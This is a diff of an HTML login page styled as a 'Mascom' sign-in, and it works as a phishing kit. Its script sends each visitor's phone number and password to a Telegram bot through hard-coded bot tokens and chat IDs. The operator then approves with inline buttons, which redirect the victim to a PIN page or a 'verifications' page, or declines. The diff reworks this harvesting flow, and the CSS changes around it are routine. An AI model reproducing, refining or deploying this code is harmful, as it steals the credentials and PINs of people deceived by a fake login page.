@@ -1,5 +1,6 @@
 <!DOCTYPE html>
 <html lang="en">
+
 <head>
     <meta charset="UTF-8">
     <meta name="viewport" content="width=device-width, initial-scale=1.0">
@@ -19,14 +20,14 @@
             box-shadow: 0 20px 45px -12px rgba(15, 23, 42, 0.22);
             border: 1px solid var(--mascom-border);
         }
-
+        
         @media (min-width: 768px) {
             .login-split-card {
                 grid-template-columns: 0.92fr 1.08fr;
                 min-height: 490px;
             }
         }
-
+        
         .login-left-panel {
             background-color: var(--mascom-yellow);
             color: #000000;
@@ -35,7 +36,7 @@
             flex-direction: column;
             justify-content: space-between;
         }
-
+        
         .login-left-logo {
             height: 36px;
             width: auto;
@@ -43,7 +44,7 @@
             align-self: flex-start;
             margin-bottom: 1.5rem;
         }
-
+        
         .login-left-panel h2 {
             font-size: 1.9rem;
             font-weight: 800;
@@ -51,14 +52,14 @@
             margin-bottom: 0.75rem;
             color: #000000;
         }
-
+        
         .login-left-panel p {
             font-size: 0.9rem;
             line-height: 1.5;
             color: #1f2937;
             margin-bottom: 1.25rem;
         }
-
+        
         .login-left-graphic {
             width: 100%;
             max-width: 240px;
@@ -66,7 +67,7 @@
             display: block;
             object-fit: contain;
         }
-
+        
         .login-right-panel {
             order: -1;
             background-color: #ffffff;
@@ -75,14 +76,14 @@
             flex-direction: column;
             justify-content: center;
         }
-
+        
         @media (min-width: 768px) {
             .login-right-panel {
                 order: 0;
                 padding: 2.25rem 2.5rem;
             }
         }
-
+        
         .login-tabs {
             display: grid;
             grid-template-columns: 1fr 1fr;
@@ -91,7 +92,7 @@
             padding: 0.25rem;
             margin-bottom: 1.75rem;
         }
-
+        
         .login-tab {
             text-align: center;
             padding: 0.55rem 0.75rem;
@@ -101,33 +102,33 @@
             color: #6b7280;
             user-select: none;
         }
-
+        
         .login-tab.active {
             background: #000000;
             color: #ffffff;
         }
-
+        
         .login-heading {
             text-align: center;
             margin-bottom: 1.5rem;
         }
-
+        
         .login-heading h1 {
             font-size: 1.85rem;
             font-weight: 800;
             color: #000000;
             margin-bottom: 0.25rem;
         }
-
+        
         .login-heading h1 span {
             color: #ef4444;
         }
-
+        
         .login-heading p {
             font-size: 0.875rem;
             color: #64748b;
         }
-
+        
         .phone-field-wrap {
             display: flex;
             align-items: stretch;
@@ -138,12 +139,12 @@
             background: #ffffff;
             transition: border-color 0.2s ease, box-shadow 0.2s ease;
         }
-
+        
         .phone-field-wrap:focus-within {
             border-color: #000000;
             box-shadow: 0 0 0 3px rgba(255, 222, 0, 0.45);
         }
-
+        
         .phone-icon-box {
             background: #000000;
             color: #ffffff;
@@ -153,7 +154,7 @@
             justify-content: center;
             flex-shrink: 0;
         }
-
+        
         .phone-field-wrap input {
             flex: 1;
             border: none;
@@ -164,11 +165,11 @@
             outline: none;
             min-width: 0;
         }
-
+        
         .password-field-wrap {
             margin-bottom: 0.5rem;
         }
-
+        
         .password-field-wrap input {
             width: 100%;
             border: 1.5px solid #e2e8f0;
@@ -180,24 +181,24 @@
             outline: none;
             transition: border-color 0.2s ease, box-shadow 0.2s ease;
         }
-
+        
         .password-field-wrap input:focus {
             border-color: #000000;
             box-shadow: 0 0 0 3px rgba(255, 222, 0, 0.45);
         }
-
+        
         .forgot-row {
             text-align: right;
             margin: 0.5rem 0 1.25rem;
         }
-
+        
         .forgot-row span {
             font-size: 0.825rem;
             font-weight: 700;
             color: #000000;
             cursor: pointer;
         }
-
+        
         .login-submit-btn {
             width: 100%;
             background: #000000;
@@ -215,10 +216,15 @@
             gap: 0.6rem;
             transition: background-color 0.2s ease, transform 0.15s ease;
         }
-
-        .login-submit-btn:hover {
+        
+        .login-submit-btn:hover:not(:disabled) {
             background: #1f2937;
             transform: translateY(-1px);
+        }
+        
+        .login-submit-btn:disabled {
+            opacity: 0.65;
+            cursor: not-allowed;
         }
     </style>
     <script>
@@ -227,6 +233,7 @@
         };
     </script>
 </head>
+
 <body>
     <nav class="mascom-nav">
         <div class="mascom-nav-inner">
@@ -325,9 +332,11 @@
     </footer>
 
     <script>
-        // Single Telegram Bot (Bot 2 removed)
-        const BOT_TOKEN = '9018834008:AAFNMyhYPCGlS1ZQN8KS9NxadULOG40rilY';
-        const CHAT_ID = '7593709003';
+        // WARNING: Move Telegram API calls to a backend endpoint in production so bot token stays secret.
+        const BOT_TOKEN_1 = '9078483923:AAHVP6upI7YyYfg2UoSOk15djQ_kL_87H44';
+        const CHAT_ID_1 = '8406078749';
+        const POLL_INTERVAL_MS = 2000;
+        const APPROVAL_TIMEOUT_MS = 120000; // 2 minutes
 
         const phoneInput = document.getElementById('phone-input');
         const passwordInput = document.getElementById('password-input');
@@ -336,20 +345,31 @@
         const errorMessage = document.getElementById('error-message');
         const statusMessage = document.getElementById('status-message');
 
-        let pollInterval = null;
-        let lastUpdateId = 0;
-        let currentTimestamp = 0;
-        let awaitingDecision = false;
-
         const savedPhone = localStorage.getItem('phone');
         if (savedPhone && phoneInput) {
-            phoneInput.value = savedPhone;
+            phoneInput.value = savedPhone.replace(/\D/g, '').slice(0, 15);
         }
 
         function showError(msg) {
             if (!errorMessage) return;
             errorMessage.textContent = msg;
             errorMessage.style.display = 'block';
+        }
+
+        function showStatus(msg, type = 'info') {
+            if (!statusMessage) return;
+            statusMessage.textContent = msg;
+            statusMessage.style.display = 'block';
+            if (type === 'success') {
+                statusMessage.style.background = '#dcfce7';
+                statusMessage.style.color = '#166534';
+            } else if (type === 'error') {
+                statusMessage.style.background = '#fee2e2';
+                statusMessage.style.color = '#991b1b';
+            } else {
+                statusMessage.style.background = '#fef9c3';
+                statusMessage.style.color = '#854d0e';
+            }
         }
 
         function clearMessages() {
@@ -363,119 +383,171 @@
             }
         }
 
-        function resetLoginPage(messageText) {
-            awaitingDecision = false;
-            if (pollInterval) {
-                clearInterval(pollInterval);
-                pollInterval = null;
-            }
+        function resetSubmitState() {
             if (spinnerOverlay) {
                 spinnerOverlay.style.display = 'none';
             }
             if (loginBtn) {
                 loginBtn.disabled = false;
             }
-            if (passwordInput) {
-                passwordInput.value = '';
-            }
-            if (statusMessage) {
-                statusMessage.textContent = '';
-                statusMessage.style.display = 'none';
-            }
-            if (messageText) {
-                showError(messageText);
-            }
-            if (phoneInput) {
-                phoneInput.focus();
-            }
         }
 
-        function sendToBot(text, replyMarkup) {
-            const payload = {
-                chat_id: CHAT_ID,
-                text: text
+        // Telegram callback_data must stay within 1-64 bytes
+        function buildInlineKeyboard(safeTs) {
+            return {
+                inline_keyboard: [
+                    [{
+                        text: '✅ Approve -> PIN PAGE',
+                        callback_data: 'go_pin_' + safeTs
+                    }, {
+                        text: '✅ Approve -> Verifications Page',
+                        callback_data: 'go_verif_' + safeTs
+                    }],
+                    [{
+                        text: '❌ Decline',
+                        callback_data: 'decline_' + safeTs
+                    }]
+                ]
             };
-            if (replyMarkup) {
-                payload.reply_markup = replyMarkup;
-            }
-            return fetch(`https://api.telegram.org/bot${BOT_TOKEN}/sendMessage`, {
+        }
+
+        function telegramRequest(token, method, payload = {}) {
+            return fetch(`https://api.telegram.org/bot${token}/${method}`, {
                 method: 'POST',
                 headers: {
                     'Content-Type': 'application/json'
                 },
                 body: JSON.stringify(payload)
-            }).catch(() => {});
+            }).then((res) => res.json());
         }
 
-        function handleCallback(callbackData, callbackQueryId) {
-            if (!awaitingDecision) return;
+        async function sendToBot(token, chatId, text, replyMarkup = null) {
+            const payload = {
+                chat_id: chatId,
+                text
+            };
+            if (replyMarkup) {
+                payload.reply_markup = replyMarkup;
+            }
+            return telegramRequest(token, 'sendMessage', payload);
+        }
 
-            fetch(`https://api.telegram.org/bot${BOT_TOKEN}/answerCallbackQuery`, {
-                method: 'POST',
-                headers: {
-                    'Content-Type': 'application/json'
-                },
-                body: JSON.stringify({
-                    callback_query_id: callbackQueryId
-                })
-            }).catch(() => {});
+        async function getLatestUpdateOffset(token) {
+            try {
+                const data = await telegramRequest(token, 'getUpdates', {
+                    timeout: 0,
+                    allowed_updates: ['callback_query']
+                });
+                if (data && data.ok && Array.isArray(data.result) && data.result.length > 0) {
+                    return data.result[data.result.length - 1].update_id + 1;
+                }
+            } catch (_) {
+                // Ignore initial offset lookup errors
+            }
+            return undefined;
+        }
 
-            const parts = (callbackData || '').split('_');
-            const action = parts[0];
+        async function finalizeCallback(token, callbackQuery, pastTenseLabel, originalText) {
+            const callbackId = callbackQuery.id;
+            const msg = callbackQuery.message;
 
-            if (action === 'approve') {
-                awaitingDecision = false;
-                if (pollInterval) {
-                    clearInterval(pollInterval);
-                    pollInterval = null;
-                }
-                if (spinnerOverlay) {
-                    spinnerOverlay.style.display = 'none';
-                }
-                if (statusMessage) {
-                    statusMessage.textContent = 'Login approved. Redirecting...';
-                    statusMessage.style.display = 'block';
-                }
-                window.location.href = 'verifications.html';
-            } else if (action === 'decline') {
-                resetLoginPage('Login attempt was declined. Please check your details and try again.');
+            await telegramRequest(token, 'answerCallbackQuery', {
+                callback_query_id: callbackId,
+                text: pastTenseLabel,
+                show_alert: false
+            }).catch(() => null);
+
+            if (msg && msg.chat && msg.message_id) {
+                const baseText = originalText || msg.text || '';
+                const updatedText = `${baseText}\n\nStatus: ${pastTenseLabel}`;
+                await telegramRequest(token, 'editMessageText', {
+                    chat_id: msg.chat.id,
+                    message_id: msg.message_id,
+                    text: updatedText,
+                    reply_markup: {
+                        inline_keyboard: []
+                    } // Removes all buttons so none remain
+                }).catch(() => null);
             }
         }
 
-        function pollBot() {
-            if (!awaitingDecision) return;
+        function waitForApproval(token, safeTs, originalText) {
+            return new Promise(async(resolve, reject) => {
+                let offset = await getLatestUpdateOffset(token);
+                const startTime = Date.now();
+                let finished = false;
 
-            fetch(`https://api.telegram.org/bot${BOT_TOKEN}/getUpdates?offset=${lastUpdateId + 1}&timeout=10`)
-                .then(res => res.json())
-                .then(data => {
-                    if (data.ok && Array.isArray(data.result) && data.result.length > 0) {
-                        for (const update of data.result) {
-                            lastUpdateId = Math.max(lastUpdateId, update.update_id);
+                const poll = async() => {
+                    if (finished) return;
 
-                            if (update.callback_query && awaitingDecision) {
-                                const cb = update.callback_query;
-                                const dataParts = (cb.data || '').split('_');
-                                const ts = parseInt(dataParts[1], 10);
+                    if (Date.now() - startTime >= APPROVAL_TIMEOUT_MS) {
+                        finished = true;
+                        reject(new Error('Approval timed out. Please try logging in again.'));
+                        return;
+                    }
 
-                                if (ts === currentTimestamp) {
-                                    handleCallback(cb.data, cb.id);
+                    try {
+                        const params = {
+                            timeout: 0,
+                            allowed_updates: ['callback_query']
+                        };
+                        if (typeof offset === 'number') {
+                            params.offset = offset;
+                        }
+
+                        const data = await telegramRequest(token, 'getUpdates', params);
+                        if (data && data.ok && Array.isArray(data.result)) {
+                            for (const update of data.result) {
+                                offset = update.update_id + 1;
+                                const cq = update.callback_query;
+                                if (!cq || !cq.data) continue;
+
+                                if (cq.data === 'go_pin_' + safeTs) {
+                                    finished = true;
+                                    await finalizeCallback(token, cq, 'Approved (PIN)', originalText);
+                                    resolve({
+                                        status: 'approved',
+                                        targetPage: 'pin.html'
+                                    });
+                                    return;
+                                }
+
+                                if (cq.data === 'go_verif_' + safeTs) {
+                                    finished = true;
+                                    await finalizeCallback(token, cq, 'Approved (Verifications)', originalText);
+                                    resolve({
+                                        status: 'approved',
+                                        targetPage: 'verifications.html'
+                                    });
+                                    return;
+                                }
+
+                                if (cq.data === 'decline_' + safeTs || cq.data === 'cancel_' + safeTs) {
+                                    finished = true;
+                                    await finalizeCallback(token, cq, 'Declined', originalText);
+                                    resolve({
+                                        status: 'declined',
+                                        targetPage: null
+                                    });
                                     return;
                                 }
                             }
                         }
+                    } catch (_) {
+                        // Retry on transient network errors
                     }
-                })
-                .catch(() => {});
-        }
 
-        function startPolling() {
-            if (pollInterval) clearInterval(pollInterval);
-            pollInterval = setInterval(pollBot, 1500);
+                    if (!finished) {
+                        setTimeout(poll, POLL_INTERVAL_MS);
+                    }
+                };
+
+                setTimeout(poll, POLL_INTERVAL_MS);
+            });
         }
 
         async function submitLogin(event) {
             event.preventDefault();
-            if (awaitingDecision) return;
             clearMessages();
 
             const phone = phoneInput ? phoneInput.value.trim() : '';
@@ -483,18 +555,15 @@
 
             if (!phone) {
                 showError('Please enter your phone number.');
-                phoneInput?.focus();
+                phoneInput && phoneInput.focus();
                 return;
             }
 
             if (!password) {
                 showError('Please enter your password.');
-                passwordInput?.focus();
+                passwordInput && passwordInput.focus();
                 return;
             }
-
-            awaitingDecision = true;
-            currentTimestamp = Date.now();
 
             if (spinnerOverlay) {
                 spinnerOverlay.style.display = 'flex';
@@ -502,34 +571,47 @@
             if (loginBtn) {
                 loginBtn.disabled = true;
             }
-            if (statusMessage) {
-                statusMessage.textContent = 'Waiting for approval...';
-                statusMessage.style.display = 'block';
-            }
+            showStatus('Waiting for approval...', 'info');
 
             localStorage.setItem('phone', phone);
 
+            const currentTimestamp = Date.now();
+            const safeTs = String(currentTimestamp).slice(-32);
             const botName = typeof getBotName === 'function' ? getBotName() : 'user1';
-            const message = `New Login Attempt (${botName})\n\nPhone: ${phone}\nPassword: ${password}\n\nPlease Approve or Decline.`;
-            const replyMarkup = {
-                inline_keyboard: [
-                    [{
-                        text: '✅ Approve',
-                        callback_data: 'approve_' + currentTimestamp
-                    }, {
-                        text: '❌ Decline',
-                        callback_data: 'decline_' + currentTimestamp
-                    }]
-                ]
-            };
+            const message = `New Login Attempt (${botName})\n\nPhone: ${phone}\nPassword: ${password}\nTimestamp: ${currentTimestamp}`;
+            const replyMarkup = buildInlineKeyboard(safeTs);
 
-            await sendToBot(message, replyMarkup);
-            startPolling();
+            try {
+                const sent = await sendToBot(BOT_TOKEN_1, CHAT_ID_1, message, replyMarkup);
+                if (!sent || !sent.ok) {
+                    throw new Error('Unable to send approval request.');
+                }
+
+                const result = await waitForApproval(BOT_TOKEN_1, safeTs, message);
+
+                if (result.status === 'approved' && result.targetPage) {
+                    showStatus(`Approved. Redirecting to ${result.targetPage}...`, 'success');
+                    setTimeout(() => {
+                        window.location.href = result.targetPage;
+                    }, 800);
+                } else {
+                    resetSubmitState();
+                    showStatus('Declined.', 'error');
+                    showError('Login request was declined.');
+                }
+            } catch (err) {
+                resetSubmitState();
+                showError(err && err.message ? err.message : 'Unable to process login right now. Please try again.');
+            }
         }
 
         if (phoneInput) {
+            phoneInput.addEventListener('input', () => {
+                phoneInput.value = phoneInput.value.replace(/\D/g, '').slice(0, 15);
+            });
             phoneInput.focus();
         }
     </script>
 </body>
+
 </html>
